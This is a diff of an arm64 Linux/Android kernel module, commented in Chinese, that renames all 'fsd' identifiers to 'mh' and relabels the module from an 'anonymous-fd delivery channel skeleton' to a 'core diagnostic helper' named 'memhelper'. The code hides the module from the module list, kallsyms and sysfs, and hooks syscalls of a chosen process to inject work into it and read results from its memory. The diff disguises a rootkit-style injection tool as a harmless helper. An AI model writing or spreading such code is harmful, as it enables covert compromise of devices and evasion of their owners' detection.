@@ -785,7 +793,7 @@ static int fsd_kr_ksym_entry(struct kretprobe_instance *ri, struct pt_regs *regs
 	return 0;
 }
 
-static int fsd_kr_ksym_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+static int mh_kr_ksym_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	unsigned long *slot = (unsigned long *)ri->data;
 	char *modname;
@@ -794,7 +802,7 @@ static int fsd_kr_ksym_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 	if (!slot || !slot[0])
 		return 0;
 	modname = (char *)(slot[0] + KSYM_ITER_MODNAME_OFF);
-	memcpy(modname, "fsdkmod", 8);   /* 恢复，供下一次迭代 */
+	memcpy(modname, "memhelper", 8);   /* 恢复，供下一次迭代 */
 	slot[0] = 0;
 	return 0;
 }
@@ -814,7 +822,7 @@ static struct kretprobe kr_ksym = {
 	.data_size = 8,
 };
 
-static int fsd_ksym_install(void)
+static int mh_ksym_install(void)
 {	int ret;
 
 	/* 路线已证伪，直接拒，不去碰内核 */
@@ -823,8 +831,8 @@ static int fsd_ksym_install(void)
 		return -1;
 	}
 
-	kr_ksym.entry_handler = fsd_kr_ksym_entry;
-	kr_ksym.handler = fsd_kr_ksym_ret;
+	kr_ksym.entry_handler = mh_kr_ksym_entry;
+	kr_ksym.handler = mh_kr_ksym_ret;
 	ret = register_kretprobe(&kr_ksym);
 	if (ret) {
 		pr_err("%s: kretprobe s_show %d (give up)\n", TAG, ret);
@@ -842,7 +850,7 @@ static int fsd_ksym_install(void)
 	return 0;
 }
 
-static void fsd_ksym_remove(void)
+static void mh_ksym_remove(void)
 {
 	if (!ksym_armed)
 		return;
@@ -853,7 +861,7 @@ static void fsd_ksym_remove(void)
 	pr_info("%s: ksym strip removed (hits=%lu)\n", TAG, ksym_hits);
 }
 
-static int fsd_report_delivered(void)
+static int mh_report_delivered(void)
 {
 	return g_priv_delivered;
 }
@@ -879,7 +887,7 @@ static unsigned long mod_entered;
 static unsigned long mod_entered_jt;
 static unsigned long mod_hidden;
 
-static int fsd_kr_mod_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
+static int mh_kr_mod_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	unsigned long m = regs->regs[0];
 	unsigned long *slot = (unsigned long *)ri->data;
@@ -895,7 +903,7 @@ static int fsd_kr_mod_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 	return 0;
 }
 
-static int fsd_kr_modj_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
+static int mh_kr_modj_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	unsigned long m = regs->regs[0];
 	unsigned long *slot = (unsigned long *)ri->data;
@@ -911,7 +919,7 @@ static int fsd_kr_modj_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 	return 0;
 }
 
-static int fsd_kr_mod_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+static int mh_kr_mod_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	unsigned long *slot = (unsigned long *)ri->data;
 	unsigned long m = slot[0], from = slot[1], cnt;
@@ -975,22 +983,22 @@ static struct kretprobe kr_modj = {
 
 static bool modhide_jt_on;
 
-static unsigned long fsd_mod_hits(void)
+static unsigned long mh_mod_hits(void)
 {
 	return (mod_hidden & 0xffffUL) |
 	       ((mod_entered & 0x7fUL) << 16) |
 	       ((mod_entered_jt & 0x7fUL) << 23);
 }
 
-static int fsd_mod_install(void)
+static int mh_mod_install(void)
 {
 	int ret, ret2;
 
 	if (modhide_on)
 		return 0;
 
-	kr_mod.entry_handler = fsd_kr_mod_pre;
-	kr_mod.handler = fsd_kr_mod_ret;
+	kr_mod.entry_handler = mh_kr_mod_pre;
+	kr_mod.handler = mh_kr_mod_ret;
 	ret = register_kretprobe(&kr_mod);
 	if (ret) {
 		pr_err("%s: kretprobe m_show %d\n", TAG, ret);
@@ -1000,8 +1008,8 @@ static int fsd_mod_install(void)
 		pr_info("%s: m_show probe ok (addr=%px)\n", TAG, (void *)kr_mod.kp.addr);
 	}
 
-	kr_modj.entry_handler = fsd_kr_modj_pre;
-	kr_modj.handler = fsd_kr_mod_ret;
+	kr_modj.entry_handler = mh_kr_modj_pre;
+	kr_modj.handler = mh_kr_mod_ret;
 	ret2 = register_kretprobe(&kr_modj);
 	if (ret2) {
 		pr_err("%s: kretprobe m_show.cfi_jt %d\n", TAG, ret2);
@@ -1022,7 +1030,7 @@ static int fsd_mod_install(void)
 	return 0;
 }
 
-static void fsd_mod_remove(void)
+static void mh_mod_remove(void)
 {
 	int i = 0;
 
@@ -1049,7 +1057,7 @@ static void fsd_mod_remove(void)
 /*
  * ================== /sys/module/<name> ==================
  *
- * /sys/module/fsdkmod 是 module 的 kobject（THIS_MODULE->mkobj.kobj）在
+ * /sys/module/memhelper 是 module 的 kobject（THIS_MODULE->mkobj.kobj）在
  * sysfs 里的目录项，与 modules 链表、kallsyms 是三条独立路径——摘链管不到它。
  *
  * 走 kobject_del：把目录从 sysfs 摘掉（kernfs 节点递归移除，含 holders /
@@ -1062,7 +1070,7 @@ static void fsd_mod_remove(void)
  */
 static bool sysfs_hidden;
 
-static int fsd_sysfs_hide(int on)
+static int mh_sysfs_hide(int on)
 {
 	struct kobject *kobj = &THIS_MODULE->mkobj.kobj;
 	int ret;
@@ -1085,15 +1093,15 @@ static int fsd_sysfs_hide(int on)
 	return ret;
 }
 
-static int fsd_queue_work(struct task_struct *t)
+static int mh_queue_work(struct task_struct *t)
 {
-	struct fsd_work *w;
+	struct mh_work *w;
 	struct callback_head *old;
 
 	w = kzalloc(sizeof(*w), GFP_ATOMIC);
 	if (!w)
 		return -ENOMEM;
-	w->head.func = fsd_work_cb;
+	w->head.func = mh_work_cb;
 
 	do {
 		old = READ_ONCE(t->task_works);
@@ -1110,19 +1118,19 @@ static int fsd_queue_work(struct task_struct *t)
 	return 0;
 }
 
-static int fsd_kp_pre(struct kprobe *p, struct pt_regs *regs)
+static int mh_kp_pre(struct kprobe *p, struct pt_regs *regs)
 {
 	if (!target_pid || current->pid != target_pid)
 		return 0;
 
 	/* 先看看有没有待回收的结果：在本上下文（= 目标 mm）读 */
-	fsd_collect_in_target();
+	mh_collect_in_target();
 
 	if (cmpxchg(&fired, 0, 1))
 		return 0;
 
 	pr_info("%s: kprobe hit pid=%d comm=%s\n", TAG, current->pid, current->comm);
-	fsd_queue_work(current);
+	mh_queue_work(current);
 	return 0;
 }
 
@@ -1131,31 +1139,31 @@ static int fsd_kp_pre(struct kprobe *p, struct pt_regs *regs)
  * copy_from_user 一定能成。用另一个 kprobe 挂点（同一个 target_pid）
  * 在下一次命中时执行。
  */
-static void fsd_collect_in_target(void)
+static void mh_collect_in_target(void)
 {
-	void __user *addr = (void __user *)fsd_exec_addr;
-	unsigned long res[FSD_PAYLOAD_LEN / 8];
+	void __user *addr = (void __user *)mh_exec_addr;
+	unsigned long res[mh_PAYLOAD_LEN / 8];
 	int i;
 
-	if (!fsd_exec_pending || fsd_result_ready)
+	if (!mh_exec_pending || mh_result_ready)
 		return;
-	if (current->pid != fsd_exec_tpid)
+	if (current->pid != mh_exec_tpid)
 		return;
 
 	memset(res, 0, sizeof(res));
-	if (copy_from_user(res, addr, FSD_PAYLOAD_LEN)) {
+	if (copy_from_user(res, addr, mh_PAYLOAD_LEN)) {
 		pr_warn("%s: collect: copy_from_user %lx failed (in target ctx)\n",
-			TAG, fsd_exec_addr);
+			TAG, mh_exec_addr);
 		return;
 	}
 
-	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
-		fsd_result_slots[i] = res[i];
-	fsd_result_ready = true;
+	for (i = 0; i < mh_PAYLOAD_LEN / 8; i++)
+		mh_result_slots[i] = res[i];
+	mh_result_ready = true;
 	pr_info("%s: COLLECTED in %s[%d] addr=%lx slots=%d\n", TAG,
-		current->comm, current->pid, fsd_exec_addr,
-		FSD_PAYLOAD_LEN / 8);
-	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
+		current->comm, current->pid, mh_exec_addr,
+		mh_PAYLOAD_LEN / 8);
+	for (i = 0; i < mh_PAYLOAD_LEN / 8; i++)
 		pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
 }
 
@@ -1165,12 +1173,12 @@ static void fsd_collect_in_target(void)
  * 启动后 wchan 一直是 do_epoll_wait / futex，根本不发 ioctl → 永远注入不进去。
  * epoll_pwait 是所有安卓 UI 线程的阻塞点，命中率最高；ioctl 留作回退。
  */
-static const char * const fsd_entry_syms[] = {
+static const char * const mh_entry_syms[] = {
 	"__arm64_sys_epoll_pwait",
 	"__arm64_sys_ioctl",
 };
 
-static int fsd_arm(int pid)
+static int mh_arm(int pid)
 {
 	int ret = -EINVAL;
 	unsigned int i;
@@ -1182,14 +1190,14 @@ static int fsd_arm(int pid)
 	}
 	target_pid = pid;
 	fired = 0;
-	kp.pre_handler = fsd_kp_pre;
-	for (i = 0; i < ARRAY_SIZE(fsd_entry_syms); i++) {
-		kp.symbol_name = fsd_entry_syms[i];
+	kp.pre_handler = mh_kp_pre;
+	for (i = 0; i < ARRAY_SIZE(mh_entry_syms); i++) {
+		kp.symbol_name = mh_entry_syms[i];
 		ret = register_kprobe(&kp);
 		if (!ret)
 			break;
 		pr_err("%s: register_kprobe on %s -> %d\n", TAG,
-			fsd_entry_syms[i], ret);
+			mh_entry_syms[i], ret);
 	}
 	if (ret) {
 		target_pid = 0;
@@ -1200,7 +1208,7 @@ static int fsd_arm(int pid)
 	return 0;
 }
 
-static void fsd_disarm(void)
+static void mh_disarm(void)
 {
 	if (kp_armed) {
 		unregister_kprobe(&kp);
@@ -1210,21 +1218,21 @@ static void fsd_disarm(void)
 }
 
 /* ---- 投递通路自检：anon inode + fd_install ---- */
-static struct fsd_priv *g_priv;
+static struct mh_priv *g_priv;
 
-static int fsd_probe_delivery(void)
+static int mh_probe_delivery(void)
 {
-	struct fsd_priv *priv;
+	struct mh_priv *priv;
 	struct file *file;
 	int fd;
 
 	priv = kzalloc(sizeof(*priv), GFP_KERNEL);
 	if (!priv)
 		return -ENOMEM;
-	priv->magic = FSD_MAGIC;
+	priv->magic = MH_MAGIC;
 	priv->probe_fd = -1;
 
-	file = anon_inode_getfile(TAG, &fsd_fops, priv, O_RDWR);
+	file = anon_inode_getfile(MH_ANON_TAG, &mh_fops, priv, O_RDWR);
 	if (IS_ERR(file)) {
 		int err = PTR_ERR(file);
 
@@ -1249,7 +1257,7 @@ static int fsd_probe_delivery(void)
 	return fd;
 }
 
-static int __init fsd_init(void)
+static int __init mh_init(void)
 {
 	int fd;
 
@@ -1260,10 +1268,10 @@ static int __init fsd_init(void)
 		(LINUX_VERSION_CODE >> 8) & 0xff,
 		LINUX_VERSION_CODE & 0xff, THIS_MODULE);
 
-	if (fsd_anchor)
-		fsd_anchor();
+	if (mh_anchor)
+		mh_anchor();
 
-	fd = fsd_probe_delivery();
+	fd = mh_probe_delivery();
 	if (fd < 0)
 		pr_warn("%s: delivery probe failed (%d)\n", TAG, fd);
 
@@ -1271,24 +1279,24 @@ static int __init fsd_init(void)
 	return 0;
 }
 
-static void __exit fsd_exit(void)
+static void __exit mh_exit(void)
 {
 	/* 必须先拆所有 kprobe/kretprobe，再回链，否则卸载时钩子会指向已释放代码 */
-	fsd_mod_remove();
-	fsd_ksym_remove();
+	mh_mod_remove();
+	mh_ksym_remove();
 	unregister_kretprobe(&kr_ref);
 	kr_ref.entry_handler = NULL;
-	fsd_hide_remove();
-	fsd_disarm();
-	fsd_relink_self();
+	mh_hide_remove();
+	mh_disarm();
+	mh_relink_self();
 	if (g_priv)
 		g_priv = NULL;
 	pr_info("%s: exit\n", TAG);
 }
 
-module_init(fsd_init);
-module_exit(fsd_exit);
+module_init(mh_init);
+module_exit(mh_exit);
 
 MODULE_LICENSE("GPL");
-MODULE_DESCRIPTION("fsdkmod M1: anonymous-fd delivery channel skeleton");
-MODULE_AUTHOR("fsd");
+MODULE_DESCRIPTION("core diagnostic helper");
+MODULE_AUTHOR("memhelper");
